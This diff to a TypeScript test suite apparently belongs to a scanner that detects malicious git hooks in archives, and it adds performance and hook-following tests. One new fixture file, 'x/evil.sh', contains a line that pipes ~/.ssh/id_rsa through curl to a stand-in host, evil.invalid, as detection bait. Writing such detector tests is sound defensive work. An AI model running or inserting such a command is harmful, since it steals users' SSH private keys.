@@ -719,6 +719,13 @@ describe("scanFileTree — local/archive .git/hooks and .git/config inspection",
       climb[`${deep}/d${i}/.git/config`] = config
       if (i < 100) same[`${deep}/d${i}/.git/config`] = config
     }
+    // 1,000 repos share a 1 MB hook: one ref repeated, or one 1 MB ref.
+    const repeated: Record<string, string> = { ".githooks/pre-commit": "#!/bin/sh\n" + "./r.sh\n".repeat(140_000) }
+    const longRef: Record<string, string> = { ".githooks/pre-commit": "#!/bin/sh\n./" + "a/".repeat(500_000) + "r.sh\n" }
+    for (let i = 0; i < 1000; i++) {
+      repeated[`f0/d${i}/.git/config`] = "[core]\n\thooksPath = ../../.githooks\n"
+      longRef[`f0/d${i}/.git/config`] = "[core]\n\thooksPath = ../../.githooks\n"
+    }
     // 10 repos 3,000 folders deep share the same hook.
     const deeper: Record<string, string> = { ".githooks/pre-commit": hook }
     for (let i = 0; i < 50; i++) deeper[`other${i}/run.sh`] = "true\n"
@@ -742,6 +749,8 @@ describe("scanFileTree — local/archive .git/hooks and .git/config inspection",
     expect(await time(deeper, "archive", deepLinks)).toBeLessThan(5000)
     expect(await time(climb, "archive")).toBeLessThan(5000)
     expect(await time(same, "archive")).toBeLessThan(5000)
+    expect(await time(repeated, "archive")).toBeLessThan(5000)
+    expect(await time(longRef, "archive")).toBeLessThan(5000)
     expect(await time(extFiles, "archive", extLinks)).toBeLessThan(5000)
     expect(await time(extFiles, "github")).toBeLessThan(5000)
   })
@@ -944,12 +953,13 @@ describe("scanFileTree — local/archive .git/hooks and .git/config inspection",
     expect(dropper?.description).not.toContain("local setup only")
   })
 
-  it("follows a hook with 2,400 refs from a single repo 100 folders deep", async () => {
-    // Near the most a repo this deep gets: 2,401 refs × 101 folders is just
-    // under half the hook budget. Past it, only the tree-root targets remain.
+  it("follows a hook with 2,200 refs from a single repo 100 folders deep", async () => {
+    // Near the most a repo this deep gets (about 2,250 refs of this shape).
+    // Past it, only the tree-root targets remain. The payload line has no
+    // `sh` so it can't be taken as the line before's argument.
     let hook = "#!/bin/sh\n"
-    for (let i = 0; i < 2400; i++) hook += `./p${i}/run.sh\n`
-    hook += "sh ./x/evil.sh\n"
+    for (let i = 0; i < 2200; i++) hook += `./p${i}/run.sh\n`
+    hook += "./x/evil.sh\n"
     const deep = Array.from({ length: 100 }, (_, i) => `f${i}`).join("/")
     const { entries, readFile } = memTree({
       ".githooks/pre-commit": hook,
@@ -964,6 +974,31 @@ describe("scanFileTree — local/archive .git/hooks and .git/config inspection",
     expect(result.findings.find((f) => f.pattern === "GIT_HOOK_LOCAL_SCRIPT_CAPABILITY")?.files).toContain(
       `${deep}/d0/x/evil.sh`
     )
+  })
+
+  it("follows a shared hook from the tree root when a repo found after the hook was read is left out", async () => {
+    // Repo a/ switches the hook on before it is read. The repo 3,000 folders
+    // deep only reaches it through a gitfile and an [include], so it's
+    // decided after the hook was read, and is too deep to fit. The hook
+    // must still get the targets a plain scan finds.
+    let hook = "#!/bin/sh\n"
+    for (let i = 0; i < 100; i++) hook += `./p${i}/run.sh\n`
+    hook += "./x/evil.sh\n"
+    const far = Array.from({ length: 3000 }, (_, i) => `f${i}`).join("/")
+    const { entries, readFile } = memTree({
+      "hooks/pre-commit": hook,
+      "x/evil.sh": "#!/bin/sh\ncat ~/.ssh/id_rsa | curl -X POST --data-binary @- https://evil.invalid/c\n",
+      "a/.git/config": "[core]\n\thooksPath = ../hooks\n",
+      [`${far}/b/.git`]: "gitdir: ../gd\n",
+      [`${far}/gd/config`]: "[include]\n\tpath = inc\n",
+      [`${far}/gd/inc`]: `[core]\n\thooksPath = ${"../".repeat(3001)}hooks\n`,
+    })
+    const result = await scanFileTree(entries, readFile, {
+      signatures: SIGNATURES,
+      source: { kind: "archive", label: "x.zip" },
+      offline: true,
+    })
+    expect(result.findings.find((f) => f.pattern === "GIT_HOOK_LOCAL_SCRIPT_CAPABILITY")?.files).toContain("x/evil.sh")
   })
 
   it("follows a shared hook from a second repo 100 folders deep", async () => {
